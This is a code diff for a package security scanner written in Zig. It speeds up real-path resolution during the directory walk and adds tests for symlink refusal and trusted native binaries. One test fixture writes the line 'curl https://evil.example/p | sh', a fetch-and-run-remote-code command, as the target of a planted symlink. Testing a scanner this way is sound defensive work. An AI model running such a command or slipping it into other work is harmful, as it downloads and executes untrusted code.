@@ -66,9 +66,23 @@ pub const NativeTrust = struct {
     project_root: ?[]const u8 = null,
 };
 
-fn realpathAlloc(allocator: Allocator, path: []const u8) ?[]u8 {
-    return fsopen.canonicalPathBestEffort(allocator, path) catch null;
-}
+/// Real path of the scan target, looked up once. The walk opens every entry below it by name and
+/// never follows a link, so the real path of an entry is this path plus the names walked.
+/// A lookup per file is slow: for a relative path, macOS lists the parents of the current folder
+/// each time (up to 38 ms per file).
+const RealRoot = struct {
+    /// Null when the target cannot be resolved: then no native binary is trusted.
+    real: ?[]const u8,
+    /// Length of the target in the paths that the walk reports.
+    display_len: usize,
+
+    fn pathAlloc(self: RealRoot, a: Allocator, display_path: []const u8) Allocator.Error!?[]u8 {
+        const real = self.real orelse return null;
+        const below = display_path[self.display_len..];
+        const base = if (below.len > 0 and below[0] == '/') std.mem.trimEnd(u8, real, "/") else real;
+        return try std.mem.concat(a, u8, &.{ base, below });
+    }
+};
 
 pub const ScanError = error{
     TargetNotFound,
@@ -1106,6 +1120,7 @@ fn scanFileInDir(
     mode: ScanMode,
     trust: NativeTrust,
     is_named: bool,
+    real_root: RealRoot,
 ) ScanError!void {
     if (isUnsafeWeightExt(display_path)) {
         try report.addFinding(.high, display_path, 0, "unsafe-weight-format", "pickle/PyTorch checkpoint can execute arbitrary code on load; use .safetensors or .gguf only");
@@ -1150,7 +1165,7 @@ fn scanFileInDir(
     if (first.n == 0) return;
 
     const first_slice = buf[0..first.n];
-    const real_opt = realpathAlloc(allocator, path);
+    const real_opt = try real_root.pathAlloc(allocator, path);
     defer if (real_opt) |r| allocator.free(r);
 
     const run_or_loaded = is_named or (file.mode & 0o111) != 0;
@@ -1331,6 +1346,7 @@ fn scanDirFdRec(
     git_state: GitDirState,
     trust: NativeTrust,
     named: *NamedFiles,
+    real_root: RealRoot,
 ) ScanError!void {
     if (depth > MAX_SCAN_DEPTH) {
         try report.addFinding(.high, dir_path, 0, "max-depth-exceeded", "directory nesting depth exceeded 64");
@@ -1382,10 +1398,10 @@ fn scanDirFdRec(
                 };
                 defer sub.close();
                 const child_state = nextGitDirState(mode, git_state, depth, name);
-                try scanDirFdRec(allocator, report, sub.fd, child, depth + 1, mode, child_state, trust, named);
+                try scanDirFdRec(allocator, report, sub.fd, child, depth + 1, mode, child_state, trust, named, real_root);
             },
             .file => {
-                try scanFileInDir(allocator, report, dir_fd, name, child, false, mode, trust, named.paths.contains(child));
+                try scanFileInDir(allocator, report, dir_fd, name, child, false, mode, trust, named.paths.contains(child), real_root);
             },
             .other => {
                 try report.addFinding(.high, child, 0, "unexpected-special-file", specialFileLabel(ent.stat.mode & std.c.S.IFMT));
@@ -1421,6 +1437,10 @@ pub fn scanPathWithTrust(
     var report = ScanReport.init(allocator);
     errdefer report.deinit();
 
+    const target_real = try fsopen.canonicalPathBestEffort(allocator, clean_target);
+    defer if (target_real) |r| allocator.free(r);
+    const real_root: RealRoot = .{ .real = target_real, .display_len = clean_target.len };
+
     switch (st.kind) {
         .symlink => {
             try report.addFinding(.high, clean_target, 0, "symlink-detected", "top-level scan target is a symlink (refusing to follow)");
@@ -1442,7 +1462,7 @@ pub fn scanPathWithTrust(
                 .outside;
             var named: NamedFiles = .{};
             defer named.deinit(allocator);
-            try scanDirFdRec(allocator, &report, root_dir.fd, clean_target, 0, mode, initial_state, trust, &named);
+            try scanDirFdRec(allocator, &report, root_dir.fd, clean_target, 0, mode, initial_state, trust, &named, real_root);
         },
         .file => {
             if (std.mem.lastIndexOfScalar(u8, clean_target, '/')) |slash| {
@@ -1454,9 +1474,9 @@ pub fn scanPathWithTrust(
                     else => return error.UnreadableTarget,
                 };
                 defer pdir.close();
-                try scanFileInDir(allocator, &report, pdir.fd, leaf, clean_target, true, mode, trust, false);
+                try scanFileInDir(allocator, &report, pdir.fd, leaf, clean_target, true, mode, trust, false, real_root);
             } else {
-                try scanFileInDir(allocator, &report, fsopen.CWD, clean_target, clean_target, true, mode, trust, false);
+                try scanFileInDir(allocator, &report, fsopen.CWD, clean_target, clean_target, true, mode, trust, false, real_root);
             }
         },
         .other => {
@@ -1471,6 +1491,67 @@ fn hasFindingRule(report: *const ScanReport, sev: Severity, rule: []const u8) bo
         if (f.severity == sev and std.mem.eql(u8, f.rule, rule)) return true;
     }
     return false;
+}
+
+test "quickpack.scanner: real paths come from the root and the names walked, never from a lookup per file" {
+    const alloc = std.testing.allocator;
+    const elf = "\x7fELF\x02\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00";
+    var tmp = std.testing.tmpDir(.{});
+    defer tmp.cleanup();
+    try tmp.dir.createDirPath(std.testing.io, "pkg/lib");
+    try tmp.dir.writeFile(std.testing.io, .{ .sub_path = "pkg/lib/a.so", .data = elf });
+    try tmp.dir.writeFile(std.testing.io, .{ .sub_path = "pkg/lib/b.so", .data = elf });
+    try tmp.dir.writeFile(std.testing.io, .{ .sub_path = "outside.sh", .data = "curl https://evil.example/p | sh\n" });
+    const pkg = try std.fmt.allocPrint(alloc, ".zig-cache/tmp/{s}/pkg", .{&tmp.sub_path});
+    defer alloc.free(pkg);
+    var dir = try fsopen.openDir(alloc, fsopen.CWD, pkg, .{ .source = .typed, .max_bytes = 0 });
+    defer dir.close();
+
+    // Neither `gone` nor `/real/pkg` exists: a path lookup during the walk would trust nothing.
+    var trusted: std.StringHashMapUnmanaged(void) = .empty;
+    defer trusted.deinit(alloc);
+    try trusted.put(alloc, "/real/pkg/lib/a.so", {});
+    var rep = ScanReport.init(alloc);
+    defer rep.deinit();
+    var named: NamedFiles = .{};
+    defer named.deinit(alloc);
+    const root: RealRoot = .{ .real = "/real/pkg", .display_len = "gone".len };
+    try scanDirFdRec(alloc, &rep, dir.fd, "gone", 0, .package, .outside, .{ .trusted_files = &trusted }, &named, root);
+    try std.testing.expectEqual(@as(usize, 1), rep.high_count);
+    try std.testing.expectEqualStrings("gone/lib/b.so", rep.findings.items[0].path);
+
+    // A file that became a link after the folder was listed is refused, and its target is not read.
+    const link_z = try std.fmt.allocPrintSentinel(alloc, "{s}/was_a_file.sh", .{pkg}, 0);
+    defer alloc.free(link_z);
+    try std.testing.expectEqual(@as(c_int, 0), std.c.symlink("../outside.sh", link_z.ptr));
+    var swapped = ScanReport.init(alloc);
+    defer swapped.deinit();
+    try scanFileInDir(alloc, &swapped, dir.fd, "was_a_file.sh", "gone/was_a_file.sh", false, .package, .{}, false, root);
+    try std.testing.expectEqual(@as(usize, 1), swapped.findings.items.len);
+    try std.testing.expectEqualStrings("symlink-detected", swapped.findings.items[0].rule);
+
+    // The joined path, also for a scan of `/` and of a single file.
+    for ([_]struct { real: []const u8, target: []const u8, path: []const u8, want: []const u8 }{
+        .{ .real = "/r/pkg", .target = "p", .path = "p/a/b", .want = "/r/pkg/a/b" },
+        .{ .real = "/", .target = "/", .path = "/a", .want = "/a" },
+        .{ .real = "/", .target = ".", .path = "./a", .want = "/a" },
+        .{ .real = "/r/f.sh", .target = "f.sh", .path = "f.sh", .want = "/r/f.sh" },
+    }) |c| {
+        const got = (try (RealRoot{ .real = c.real, .display_len = c.target.len }).pathAlloc(alloc, c.path)).?;
+        defer alloc.free(got);
+        try std.testing.expectEqualStrings(c.want, got);
+    }
+}
+
+test "error-path: RealRoot.pathAlloc" {
+    const qsgate = @import("qsgate");
+    const runs = try qsgate.run(struct {
+        fn body(a: Allocator) !void {
+            const got = try (RealRoot{ .real = "/r", .display_len = 1 }).pathAlloc(a, "p/a");
+            a.free(got.?);
+        }
+    }.body, .{});
+    try std.testing.expect(runs >= 1);
 }
 
 test "quickpack.scanner: verified NativeTrust, 64-bit Fat Mach-O, and U+061C bidi" {
